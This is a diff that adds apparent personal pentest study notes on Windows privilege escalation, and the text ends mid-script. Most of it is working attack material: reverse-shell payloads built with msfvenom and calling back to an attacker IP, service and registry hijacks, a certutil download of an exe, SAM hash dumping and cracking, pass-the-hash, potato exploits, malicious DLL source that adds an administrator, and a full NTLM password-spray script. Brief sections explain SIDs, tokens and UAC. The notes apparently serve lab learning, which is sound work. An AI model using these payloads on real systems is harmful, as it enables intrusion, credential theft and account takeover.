+<h3 id="weak-registry-permissions">Weak Registry Permissions</h3>
+<ul>
+<li>Write registry access can allow an attacker overwrite the image path registry key of a service . In this case service <code>regsvc</code> is vulnerable, group <code>NT AUTHORITY/INTERACTIVE</code> can overwrite registry Imagepath.</li>
+</ul>
+<p>Command-:<code>accesschk.exe /accepteula -uvwqk HKLM\System\CurrentControlSet\Services\regsvc</code></p>
+<p><img src="https://github.com/user-attachments/assets/6a9b85dd-c13d-4760-85e9-436cbbad8ba8" alt="image"></p>
+<ul>
+<li>Overwrite the image path</li>
+</ul>
+<p>Command-:<code>reg add HKLM\SYSTEM\CurrentControlSet\services\regsvc /v ImagePath /t REG_EXPAND_SZ /d C:\PrivEsc\reverse.exe /f</code></p>
+<ul>
+<li>Then, use <code>net start regsvc</code> to start revshell</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/efcddbb2-7a35-4bbf-a8f6-7d01cb1b9bfd" alt="image"></p>
+<h3 id="insecure-service-executables">Insecure Service Executables</h3>
+<ul>
+<li>An attacker can swap a services's binary executable with system privileges if it is writable by everyone.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/fc1972d0-a859-41b7-9c17-e60c52d5061e" alt="image"></p>
+<ul>
+<li>Copy and replace the binary with</li>
+</ul>
+<p><code>copy [path] [path] /Y</code></p>
+<ul>
+<li>Start the service with `net start filepermsvc</li>
+</ul>
+<h3 id="registry-autoruns">Registry Autoruns</h3>
+<ul>
+<li>Query with <code>reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run</code> to query the registry for Autorun executables</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/e1d92284-a179-4105-9407-9a4821568a8d" alt="image"></p>
+<ul>
+<li>
+<p>Query with accesschk to see if it is writable by everyone</p>
+<p>Command-: <code>C:\PrivEsc\accesschk.exe /accepteula -wvu &quot;C:\Program Files\Autorun Program\program.exe&quot;</code></p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/9d38a137-2369-456b-aeac-99ef3b93ffd4" alt="image"></p>
+<ul>
+<li>
+<p>Copy your reverse shell executable to the autorun executable path</p>
+</li>
+<li>
+<p>You should not have to authenticate to trigger it, however if the payload does not fire, log in as an admin (admin/password123) to trigger it. Note that in a real world engagement, you would have to wait for an administrator to log in themselves</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/19321af4-8ba3-427d-afba-12c00530e99f" alt="image"></p>
+<h3 id="using-rdesktop-to-login-to-rdp">Using rdesktop to login to rdp</h3>
+<ul>
+<li>Use <code>rdesktop -u [user] [ip]</code></li>
+</ul>
+<h3 id="generating-an-msi-payload-with-msfvenom">Generating an msi payload with msfvenom</h3>
+<ul>
+<li>
+<p>Use:</p>
+<pre><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST= LPORT=[port] -f msi -o saucy.msi
+</code></pre>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/2de086ab-a240-46df-b9b9-55baa9f1bde7" alt="image"></p>
+<h3 id="registry-allelevated-keys">Registry AllElevated Keys</h3>
+<ul>
+<li>
+<p>AlwaysInstallElevated&quot; is a Windows Registry setting that affects the behavior of the Windows Installer service. The vulnerability arises when the &quot;AlwaysInstallElevated&quot; registry key is configured with a value of &quot;1&quot; in the Windows Registry.
+When this registry key is enabled, it allows non-administrator users to install software packages with elevated privileges. In other words, users who shouldn't have administrative rights can exploit this vulnerability to execute arbitrary code with elevated permissions, potentially compromising the security of the system.</p>
+</li>
+<li>
+<p>To check this, use query <code>reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</code> to check if the value is set to <code>1</code> or <code>0x1</code>.</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/e659baaa-85d0-45cf-ae60-a123bd769fa6" alt="image"></p>
+<ul>
+<li>Generate <code>msi</code> with msfvenow syntax below-:</li>
+</ul>
+<pre><code class="language-bash">msfvenom --platform windows --arch x64 --payload windows/x64/shell_reverse_tcp LHOST=10.0.2.4 LPORT=1337 --encoder x64/xor --iterations 9 --format msi --out AlwaysInstallElevated.msi
+</code></pre>
+<ul>
+<li>
+<p>Copy the msi payload and install with msiexec to trigger a reverse shelll</p>
+<pre><code>msiexec /quiet /qn /i [msi's path]
+</code></pre>
+</li>
+<li>
+<p>Shell</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/d8b07ea9-8e38-4e1f-a47f-4e2fb3497097" alt="image"></p>
+<ul>
+<li>Sometimes you have to use the runas command to execute the file-: e.g Runas syntax-:</li>
+</ul>
+<pre><code class="language-cmd">runas /
+user:dev-datasci-lowpriv &quot;msiexec /quiet /qn /i C:\Users\dev-datasci-low
+priv\priest.msi&quot;
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/7eef7a01-f584-487f-ad95-0839a951c098" alt="image"></p>
+<ul>
+<li>Revshell-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5f13e619-deda-4a1f-a1f3-1b5c100ddfde" alt="image"></p>
+<h3 id="saved-passwords">Saved passwords</h3>
+<ul>
+<li>
+<p>You can query registry for saved password</p>
+<pre><code>reg query HKLM /f password /t REG_SZ /s
+</code></pre>
+</li>
+<li>
+<p>or query to find admin AUTOLOGON credentials</p>
+<pre><code>reg query &quot;HKLM\Software\Microsoft\Windows NT\CurrentVersion\winlogon&quot;
+</code></pre>
+</li>
+<li>
+<p>Spawn a cmd with admin privilege with <code>winexe</code></p>
+<pre><code>winexe -U '[user]%[password]' //[ip] cmd.exe
+</code></pre>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/d1dedfcb-0c29-4d1d-8326-8de66e43a93f" alt="image"></p>
+<h3 id="paaswords-security-acount-manager-sam">Paaswords- Security Acount Manager (SAM)</h3>
+<ul>
+<li>The SAM and SYSTEM files can be used to extract user password hashes</li>
+<li>Copy it to your machine</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/54334d3b-cc07-4119-83cd-f372acd2db77" alt="image"></p>
+<ul>
+<li>
+<p>Install credump7 to dump the hashes</p>
+<pre><code>git clone https://github.com/Tib3rius/creddump7
+pip3 install pycrypto
+python3 creddump7/pwdump.py SYSTEM SAM
+</code></pre>
+</li>
+<li>
+<p>Dump the hashes with pwdump.py</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/197fbbb0-c037-4ef0-b2db-62af6d48163d" alt="image"></p>
+<ul>
+<li>Crack the NTLM(New Technology Lan Manager) hash with john</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/d9316e5c-d530-4b5c-a4e9-b0e2f2ebf4ca" alt="image"></p>
+<h3 id="cracking-with-hashcat">Cracking with Hashcat</h3>
+<ul>
+<li>Command-:<code> hashcat -m 1000 --force &lt;hash&gt; /usr/share/wordlists/rockyou.txt</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/f1705fa8-15dc-4af9-b568-63210da6e1a1" alt="image"></p>
+<ul>
+<li>Hashes result</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/d6f84f35-894d-4a50-93ab-b33ca79b9f45" alt="image"></p>
+<h3 id="passing-the-hash">Passing the hash</h3>
+<ul>
+<li>
+<p>You can use the hash to login instead of cracking the password,use <code>pth-winexe</code></p>
+<pre><code> pth-winexe -U &quot;admin%[hash]&quot; //[ip] cmd.exe
+</code></pre>
+</li>
+<li>
+<p>Remember that the hash contains both the LM and NTLM hash seperated by colon</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/4ee7eeb2-ee1f-471d-9ba7-74cddfaa4f2d" alt="image"></p>
+<h3 id="scheduled-tasks">Scheduled tasks</h3>
+<ul>
+<li>An attacker can abuse a scheduled process running a script running as <code>SYSTEM</code> with write access.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/59704788-9e65-4a01-a962-8fd5749966ce" alt="image"></p>
+<ul>
+<li>Append a line that trigger our reverse shell</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/78abb9ec-d07f-43e7-be1a-5bc2b453dcd2" alt="image"></p>
+<ul>
+<li>Reverse shell</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/fbc57a9b-54f1-49ac-88a3-ff9c37520e40" alt="image"></p>
+<h3 id="insecure-gui-apps">Insecure GUI apps</h3>
+<ul>
+<li>Abusing <code>mspaint.exe</code></li>
+<li>Double-click on the adminpaint shortcut</li>
+<li>Run this <code>tasklist /V | findstr mspaint.exe</code> to see if it is running with admin privileges</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/9284c76e-9c6a-4b6c-bcb9-fc1472de2c01" alt="image"></p>
+<ul>
+<li>Click <code>file</code> and <code>open</code>.then paste this:<code>file://c:/windows/system32/cmd.exe</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/321fe040-b73a-407a-a30c-c0294b50e1bf" alt="image"></p>
+<ul>
+<li>Press enter to spawn a command prompt with admin privileges</li>
+</ul>
+<h3 id="token-impersonation-rogue-potato">TOKEN IMPERSONATION-Rogue Potato</h3>
+<ul>
+<li>
+<p>Set up a socat redirector redirecting traffic from a port on your machine to another port on the victim machine</p>
+<pre><code>sudo socat tcp-listen:[listening port],reuseaddr,fork tcp:[target-ip]:[port]
+</code></pre>
+</li>
+<li>
+<p>Start a listener on Kali. Simulate getting a service account shell by logging into RDP as the admin user, starting an elevated command prompt (right-click -&gt; run as administrator) and using PSExec64.exe to trigger the reverse.exe executable you created with the permissions of the &quot;local service&quot; account.</p>
+<pre><code>C:\PrivEsc\PSExec64.exe -i -u &quot;nt authority\local service&quot; C:\PrivEsc\reverse.exe
+</code></pre>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/bfd711a0-b618-4bec-86b8-11367034372f" alt="image"></p>
+<ul>
+<li>
+<p>Now, in the &quot;local service&quot; reverse shell you triggered, run the RoguePotato exploit to trigger a second reverse shell running with SYSTEM privileges (update the IP address with your Kali IP accordingly):</p>
+<pre><code>C:\PrivEsc\RoguePotato.exe -r 10.10.10.10 -e &quot;C:\PrivEsc\reverse.exe&quot; -l 9999
+</code></pre>
+</li>
+<li>
+<p>System shell</p>
+</li>
+</ul>
+<h3 id="token-impersonation-printspoofer">Token Impersonation - PrintSpoofer</h3>
+<ul>
+<li>
+<p>Start a listener on Kali. Simulate getting a service account shell by logging into RDP as the admin user, starting an elevated command prompt (right-click -&gt; run as administrator) and using PSExec64.exe to trigger the reverse.exe executable you created with the permissions of the &quot;local service&quot; account:</p>
+<pre><code>C:\PrivEsc\PSExec64.exe -i -u &quot;nt authority\local service&quot; C:\PrivEsc\reverse.exe
+</code></pre>
+</li>
+<li>
+<p>Now, in the &quot;local service&quot; reverse shell you triggered, run the PrintSpoofer exploit to trigger a second reverse shell running with SYSTEM privileges (update the IP address with your Kali IP accordingly):</p>
+<pre><code> c:\PrivEsc\PrintSpoofer.exe -i -c [rev shell's path]
+</code></pre>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/980e676e-705f-4d15-9248-74d2c32f56d8" alt="image"></p>
+<ul>
+<li>Use <code>whoami /priv</code> to check for privileges</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/baf8ab23-fbd5-408d-9eb4-2e5e967d324d" alt="image"></p>
+<ul>
+<li>
+<p>Privilege Escalation automation scripts</p>
+<ul>
+<li>winPEASany.exe</li>
+<li>Seatbelt.exe</li>
+<li>PowerUp.ps1</li>
+<li>SharpUp.exe</li>
+</ul>
+</li>
+</ul>
+<h3 id="offsec">OFFSEC</h3>
+<h3 id="windows-access-control">Windows Access Control</h3>
+<ul>
+<li>Privileges on the Windows Operating System refers to permissions of a specific user to perform system related local operations.e.g add users, modifying file system.</li>
+</ul>
+<h3 id="concepts">Concepts</h3>
+<ul>
+<li>Server Identifier <code>[SID]</code></li>
+<li>Mandatory Integrity Control</li>
+<li>User Access Control</li>
+<li>Access Token</li>
+</ul>
+<h3 id="server-identifier">Server Identifier</h3>
+<ul>
+<li>A <code>SID</code> is a unique value assigned to a group and user and authenticated by windows.In the case of <code>users</code> and <code>groups</code>, it is generated by <code>Local Security Authority</code> while Doamin users and groups are created by the domain controller.The SID is generated when the user is creted and cannot be tampered with.</li>
+<li>A SID is represented by letters SRXY and <code>-</code> acts a delimeter</li>
+</ul>
+<p><code>S-R-X-Y</code></p>
+<ul>
+<li>Literal <code>S</code> indicates that the string is an SID</li>
+<li>Literal <code>R</code>stands for <code>revision</code> and that the overall SID structure is at its initial version.it is always set to 1.</li>
+<li>“X” determines the identifier authority. This is the authority that issues the SID. For example, “5” is
+the most common value for the identifier authority. It specifies <code>NT Authority</code> and is used for local
+or domain users and groups.</li>
+<li>“Y” represents the sub authorities of the identifier authority. Every SID consists of one or more sub
+authorities. This part consists of the domain identifier and relative identifier (RID). The domain
+identifier is the SID of the domain for domain users, the SID of the local machine for local users,
+and “32” for built-in principals. The RID determines principals such as users or groups.</li>
+</ul>
+<h2 id="example-of-a-sid">Example of a SID</h2>
+<p><code>S-1-5-21-1336799502-1441772794-948155058-1001</code></p>
+<ul>
+<li>
+<p>Relative identifiers start with 1000.RID <code>1001</code> will be for the second user created on the server.</p>
+</li>
+<li>
+<p>There are SIDs that have a RID under 1000, which are called well-known SIDs.These SIDs identify generic and built-in groups and users instead of specific groups and users.</p>
+<pre><code>S-1-0-0 Nobody 
+S-1-1-0 Everybody
+S-1-5-11 Authenticated Users
+S-1-5-18 Local System
+S-1-5-domainidentifier-500 Administrator
+</code></pre>
+</li>
+</ul>
+<h3 id="access-token">ACCESS TOKEN</h3>
+<ul>
+<li>Once a user gets authenticaed by Windows,a token gets generated with set of attributes which limits the type of operation carried out by the user.</li>
+<li>When a user starts a process or thread, a token will be assigned to these objects. This token, called a primary token, specifies which permissions the process or threads have when interacting with another object and is a copy of the access token of the user</li>
+<li>A thread can also have an impersonation token assigned. Impersonation tokens are used to provide a different security context than the process that owns the thread. This means that the thread interacts with objects on behalf of the impersonation token instead of the primary token of the process.</li>
+</ul>
+<h3 id="mandatory-access-control">Mandatory Access Control</h3>
+<ul>
+<li>
+<p>It uses integrity levels to determine control access to securable objects.When processes are started,they receive the integrity levels of the principal while performing the operations.</p>
+</li>
+<li>
+<p>Processes run on 4 integrity levels</p>
+<pre><code>System: SYSTEM (kernel, ...)
+High: Elevated users
+Medium: Standard users
+Low: very restricted rights often used in sandboxed[^privesc_win_sandbox] processes or for directories storing temporary data
+</code></pre>
+</li>
+</ul>
+<h3 id="user-access-control">User Access Control</h3>
+<ul>
+<li>UAC is a Windows security feature that protects the operating system by running most applications and tasks with standard user privileges, even if the user launching them is an Administrator. For this, an administrative user obtains two access tokens after a successful logon. The first token is a standard user token (or filtered admin token), which is used to perform all non-privileged operations. The second token is a regular administrator token. It will be used when the user wants to perform a privileged operation. To leverage the administrator token, a
+UAC consent prompt needs to be confirmed.</li>
+</ul>
+<h3 id="situational-awareness">SITUATIONAL AWARENESS</h3>
+<ul>
+<li>
+<p>This involves understanding  the nature of the windows system to identify potential vectors for privilege escalation.</p>
+</li>
+<li>
+<p>Important stuffs to check  are:</p>
+<ul>
+<li>Username and hostname</li>
+<li>Group memberships of the current user</li>
+<li>Existing users and groups</li>
+<li>Operating system, version and architecture</li>
+<li>Network information</li>
+<li>Installed applications</li>
+<li>Running processes</li>
+</ul>
+</li>
+</ul>
+<h3 id="groups">Groups</h3>
+<ul>
+<li>Use <code>whoami /GROUPS</code> to display the groups that the current user is a member of</li>
+</ul>
+<h3 id="users">Users</h3>
+<ul>
+<li>The next piece of information we are interested in are other users and groups on the system. We can use the <code>net user</code> command or the <code>Get-LocalUser</code> Cmdlet to obtain a list of all local users. Let’s use the latter by starting PowerShell and running Get-LocalUser</li>
+</ul>
+<pre><code class="language-bash">  powershell
+  Get-LocalUser
+</code></pre>
+<h3 id="enumerating-local-groups">Enumerating Local Groups</h3>
+<ul>
+<li>Use command <code>net LocalGroup</code> or <code>Get-LocalGroup</code> in powershell</li>
+</ul>
+<h3 id="examples-of-groups">Examples of groups</h3>
+<ul>
+<li>Members of Backup Operators can backup and restore all files on a computer, even those files
+they don’t have permissions for.</li>
+<li>Members of Remote Desktop Users can access the system with RDP, while members of Remote
+Management Users can access it with WinRM.</li>
+</ul>
+<h3 id="view-the-members-of-a-group-with-get-localgroupmember">View the members of a group with <code>Get-LocalGroupMember</code></h3>
+<ul>
+<li>Syntax-: <code>Get-LocalGroupMember &lt;Group's name&gt;</code></li>
+</ul>
+<h3 id="check-the-operating-system-version-and-architecture">Check the operating system, version, and architecture</h3>
+<ul>
+<li>Use <code>systeminfo</code></li>
+</ul>
+<h3 id="identify-network-interfaces-routes-andactive-network-connections">Identify network interfaces, routes andactive network connections</h3>
+<ul>
+<li>To list all network interfaces,use <code>ifconfig /all</code></li>
+<li>To display the routing tables, use <code>route print</code></li>
+<li>To list all active network connections we can use netstat753 with the argument -a to display all active TCP connections as well as TCP and UDP ports, -n to disable name resolution, and -o to show the process ID for each connection.Use <code>netstat -ano</code></li>
+</ul>
+<h3 id="checking-installed-applications-on-a-system">Checking installed applications on a system</h3>
+<ul>
+<li>
+<p>For 64-bit and 32-bit applications , use</p>
+<pre><code>Get-ItemProperty &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*&quot;  | select displayname
+Get-ItemProperty &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*&quot; | select displayname
+</code></pre>
+</li>
+<li>
+<p>Finding running processes, use powershell <code>Get-Process</code> cmdlet</p>
+</li>
+<li>
+<p>The listed processes might not be complete.Check for files in the <code>c:/</code> directory</p>
+</li>
+<li>
+<p>Gather more data about user with <code>net user [username]</code></p>
+</li>
+<li>
+<p><code> Remote Desktop Users or Remote Management Users</code> can access services like <code>RDP</code> or <code>WINRM</code>.</p>
+</li>
+<li>
+<p>Check Powershell history with-:<code>Get-History</code></p>
+</li>
+<li>
+<p>Most Administrators use the Clear-History770 command to clear the PowerShell history. But this Cmdlet is only clearing PowerShell’s own history, which can be retrieved with Get-History. Starting with PowerShell v5, v5.1, and v7, a module named PSReadline771 is included, which is used for line-editing and command history functionality.Interestingly, Clear-History does not clear the command history recorded by <code>PSReadline</code>. Therefore, we can check if the user in our example misunderstood the Clear-History Cmdlet to clear all traces of previous commands.</p>
+</li>
+</ul>
+<pre><code class="language-pwsh">(Get-PSReadlineOption).HistorySavePath
+</code></pre>
+<ul>
+<li></li>
+</ul>
+<hr>
+<h3 id="using-runas">Using RUNAS</h3>
+<hr>
+<ul>
+<li>If a user is not part of the group <code>remote desktop Users of Remote Management Users</code> but you have access to GUI.<code>Runas</code> can be used to spawn a command as a user.Syntax-:</li>
+</ul>
+<pre><code class="language-pwsh">runas /user:[username] cmd
+</code></pre>
+<hr>
+<h3 id="hidden-in-plain-view">Hidden in Plain view</h3>
+<hr>
+<ul>
+<li>Find files e.g &quot;.txt,ini&quot; with -: <code>Get-ChildItem</code></li>
+</ul>
+<pre><code class="language-pwsh">Get-ChildItem -Path C:\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue
+</code></pre>
+<hr>
+<h3 id="upgrading-a-shell-to-meterpreter">Upgrading a shell to meterpreter</h3>
+<ul>
+<li>
+<p>Use</p>
+<pre><code>use multi/manage/shell_to_meterpreter
+set SESSION 1
+set PAYLOAD_OVERRIDE windows/meterpreter/reverse_tcp
+set PLATFORM_OVERRIDE windows
+set PSH_ARCH_OVERRIDE x64
+</code></pre>
+</li>
+<li>
+<p>Search for <code>search_to_meterpreter</code> with <code>search &lt;keyword&gt;</code></p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/3d6e3cb1-ba21-4fa1-a890-f2d729f60129" alt="image"></p>
+<ul>
+<li>Type, <code>use 0</code> or <code>use &lt;keyword&gt;</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5eebe888-3445-4e08-8f1f-465fddbd6560" alt="image"></p>
+<ul>
+<li>Use options to show options</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/b5a65c68-5508-457f-9117-a854cd2a6a82" alt="image"></p>
+<ul>
+<li>Then,check for sessions with <code>sessions -i</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/6b32651e-062f-4436-adba-7850146aaf24" alt="image"></p>
+<ul>
+<li>RUn</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/918845c9-68fb-4d27-9c9e-a03df77f8e24" alt="image"></p>
+<h3 id="using-msfconsole-hashdump-rb-script">Using Msfconsole Hashdump rb script</h3>
+<ul>
+<li>Shell must be a meterpreter shell,run <code>search &quot;hashdump&quot;</code> to search for hashdump and follow the process in a picture</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/35ad8d4e-a149-4bb4-a1ca-191e3908dd03" alt="image"></p>
+<ul>
+<li>Result</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/bc8f3974-c833-4df7-ab61-bd5081fb4f26" alt="image"></p>
+<ul>
+<li>
+<p>Use <code>john</code> to crack the hash</p>
+<pre><code>john --format=NT --wordlist=/home/sensei/rockyou.txt hashfile
+</code></pre>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/b84b14f0-afde-4068-9c41-4aad6dbf3aa5" alt="image"></p>
+<hr>
+<h3 id="using-certutil-exe-to-copy-files">Using <code>certutil.exe</code> to copy files</h3>
+<p><code>certutil.exe -urlcache -f http://10.0.0.5/40564.exe bad.exe</code></p>
+<hr>
+<h3 id="abusing-autoruns">Abusing autoruns</h3>
+<ul>
+<li>Run <code>C:\Users\User\Desktop\Tools\Autoruns\Autoruns64.exe</code> in cmd to check for <code>logon</code> autorun</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/df520e32-7cce-4f44-9348-19338d37fc80" alt="image"></p>
+<ul>
+<li>Use `C:\Users\User\Desktop\Tools\Accesschk\accesschk64.exe -wvu &quot;C:\Program Files\Autorun Program\program.exe&quot; to check for permission.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/f57d8100-6e70-4949-9bc4-1a9dd3d8a7d0" alt="image"></p>
+<ul>
+<li>We have write access to the file,I exploited it by copying a revshell to replace it.</li>
+</ul>
+<hr>
+<h3 id="copying-files-to-the-attack-machine">Copying files to the attack machine</h3>
+<ul>
+<li>Use</li>
+</ul>
+<p><code>copy &lt;file&gt; \\&lt;ip&gt;\&lt;share&gt;</code></p>
+<p><img src="https://github.com/user-attachments/assets/54e50dd4-507b-49c2-a60a-3a17484183ac" alt="image"></p>
+<h3 id="dll-hijacking">DLL Hijacking</h3>
+<ul>
+<li>Open <code>Process Monitor</code> and check for a program missing a dll</li>
+<li>Create a malicious dll with <code>x86_64-w64-mingw32-gcc windows_dll.c -shared -o hijackme2.dll</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/84c362fa-f3fa-47ab-9f39-a47c1dedc4a8" alt="image"></p>
+<ul>
+<li>Copy the malicious dll to the location.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/0e864d2f-9c76-4609-929a-2fedb9636b86" alt="image"></p>
+<ul>
+<li>Then,use <code>sc</code> to start the service with <code>sc start &lt;service&gt;</code>.You can stop a service with <code>sc stop &lt;service&gt;</code>.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/ee609183-86c9-4828-90db-0871fb1ddedb" alt="image"></p>
+<ul>
+<li>Malicious code for the dll</li>
+</ul>
+<pre><code class="language-c">// For x64 compile with: x86_64-w64-mingw32-gcc windows_dll.c -shared -o output.dll
+// For x86 compile with: i686-w64-mingw32-gcc windows_dll.c -shared -o output.dll
+
+#include &lt;windows.h&gt;
+
+BOOL WINAPI DllMain (HANDLE hDll, DWORD dwReason, LPVOID lpReserved) {
+    if (dwReason == DLL_PROCESS_ATTACH) {
+        system(&quot;cmd.exe /k net localgroup administrators user /add&quot;);
+        ExitProcess(0);
+    }
+    return TRUE;
+}
+</code></pre>
+<hr>
+<h3 id="hot-potato-exploitation-for-windows-7">Hot Potato exploitation for windows 7</h3>
+<p><img src="https://github.com/user-attachments/assets/25885a6e-ee43-4254-bd61-ca3e95858c89" alt="image"></p>
+<ul>
+<li>
+<p>Process-:</p>
+<ul>
+<li><code>powershell.exe -nop -ep bypass</code></li>
+<li>Import the <code>tater.ps1</code> script <code>Import-Module C:\Users\User\Desktop\Tools\Tater\Tater.ps1</code></li>
+<li>Execute a command with the imported module <code>Invoke-Tater -Trigger 1 -Command &quot;net localgroup administrators user /add&quot;</code></li>
+</ul>
+</li>
+<li>
+<p>Check if it worked by running <code>net localgroup administrators</code></p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/4e388732-fed2-4187-9eb1-af7b07b79824" alt="image"></p>
+<hr>
+<h3 id="reference">Reference-:</h3>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://github.com/Kevin-Robertson/Tater">Tater's script repo</a></li>
+</ul>
+<hr>
+<h3 id="password-mining-escalation-memory">Password Mining Escalation - Memory</h3>
+<ul>
+<li>Open command prompt and type: msfconsole</li>
+<li>In Metasploit (msf &gt; prompt) type: use auxiliary/server/capture/http_basic</li>
+<li>In Metasploit (msf &gt; prompt) type: set uripath x</li>
+<li>In Metasploit (msf &gt; prompt) type: run</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/e5a34e1c-9a09-4b5a-bdf9-8526c3df4d33" alt="image"></p>
+<ul>
+<li>Load the basic http site on internet explorer <code>iexplore.exe</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/3e29ed28-18ac-421b-8c52-ca2b035095a9" alt="image"></p>
+<ul>
+<li>Go to taskmgr <code>taskmgr.exe</code> and create a dump</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/3a4e8821-5d2e-4fc8-9ed3-a45bbd234403" alt="image"></p>
+<ul>
+<li>Copy the dump and grep for <code>Authorization: Basic</code></li>
+</ul>
+<h3 id="ad-cheatsheet">AD Cheatsheet</h3>
+<p><a target="_blank" rel="noopener" href="https://www.hackthebox.com/blog/active-directory-penetration-testing-cheatsheet-and-guide">HTB</a></p>
+<hr>
+<h3 id="learning-ad-exploitation">Learning AD exploitation</h3>
+<hr>
+<h3 id="dns-setting-in-network-configuration">DNS setting in Network Configuration</h3>
+<p><img src="https://github.com/user-attachments/assets/0ed25f47-948d-401a-86c9-39939b5b519f" alt="image"></p>
+<p>Remove 8.8.8.8</p>
+<ul>
+<li>Then, use <code>systemctl restart NetworkManager</code> to restart networkmanager</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/71c18d06-828f-4091-88df-4100e56fdd0b" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/8432cd08-493b-4692-a414-0699e1065797" alt="image"></p>
+<ul>
+<li>Services applying NTLM can sometimes be facing the internet e.g</li>
+</ul>
+<pre><code class="language-python3">    Internally-hosted Exchange (Mail) servers that expose an Outlook Web App (OWA) login portal.
+    Remote Desktop Protocol (RDP) service of a server being exposed to the internet.
+    Exposed VPN endpoints that were integrated with AD.
+    Web applications that are internet-facing and make use of NetNTLM.
+</code></pre>
+<ul>
+<li>Script from thm to bruteforce credentials</li>
+</ul>
+<pre><code>#!/usr/bin/python3
+
+import requests
+from requests_ntlm import HttpNtlmAuth
+import sys, getopt
+
+class NTLMSprayer:
+    def __init__(self, fqdn):
+        self.HTTP_AUTH_FAILED_CODE = 401
+        self.HTTP_AUTH_SUCCEED_CODE = 200
+        self.verbose = True
+        self.fqdn = fqdn
+
+    def load_users(self, userfile):
+        self.users = []
+        lines = open(userfile, 'r').readlines()
+        for line in lines:
+            self.users.append(line.replace(&quot;\r&quot;, &quot;&quot;).replace(&quot;\n&quot;, &quot;&quot;))
+
+    def password_spray(self, password, url):
+        print (&quot;[*] Starting passwords spray attack using the following password: &quot; + password)
+        count = 0
+        for user in self.users:
+            response = requests.get(url, auth=HttpNtlmAuth(self.fqdn + &quot;\\&quot; + user, password))
+            if (response.status_code == self.HTTP_AUTH_SUCCEED_CODE):
+                print (&quot;[+] Valid credential pair found! Username: &quot; + user + &quot; Password: &quot; + password)
+                count += 1
+                continue
+            if (self.verbose):
+                if (response.status_code == self.HTTP_AUTH_FAILED_CODE):
+                    print (&quot;[-] Failed login with Username: &quot; + user)
+        print (&quot;[*] Password spray attack completed, &quot; + str(count) + &quot; valid credential pairs found&quot;)
+
+def main(argv):
+    userfile = ''
+    fqdn = ''
+    password = ''
+    attackurl = ''
+
+    try:
+        opts, args = getopt.getopt(argv, &quot;hu:f:p:a:&quot;, [&quot;userfile=&quot;, &quot;fqdn=&quot;, &quot;password=&quot;, &quot;attackurl=&quot;])
+    except getopt.GetoptError:
+        print (&quot;ntlm_passwordspray.py -u &lt;userfile&gt; -f &lt;fqdn&gt; -p &lt;password&gt; -a &lt;attackurl&gt;&quot;)
+        sys.exit(2)
+
+    for opt, arg in opts:
+        if opt == '-h':
+            print (&quot;ntlm_passwordspray.py -u &lt;userfile&gt; -f &lt;fqdn&gt; -p &lt;password&gt; -a &lt;attackurl&gt;&quot;)
+            sys.exit()
+        elif opt in (&quot;-u&quot;, &quot;--userfile&quot;):
+            userfile = str(arg)
+        elif opt in (&quot;-f&quot;, &quot;--fqdn&quot;):
+            fqdn = str(arg)
+        elif opt in (&quot;-p&quot;, &quot;--password&quot;):
+            password = str(arg)
+        elif opt in (&quot;-a&quot;, &quot;--attackurl&quot;):
+            attackurl = str(arg)
+
+    if (len(userfile) &gt; 0 and len(fqdn) &gt; 0 and len(password) &gt; 0 and len(attackurl) &gt; 0):
+        #Start attack
+        sprayer = NTLMSprayer(fqdn)
+        sprayer.load_users(userfile)
+        sprayer.password_spray(password, attackurl)
+        sys.exit()
+    else:
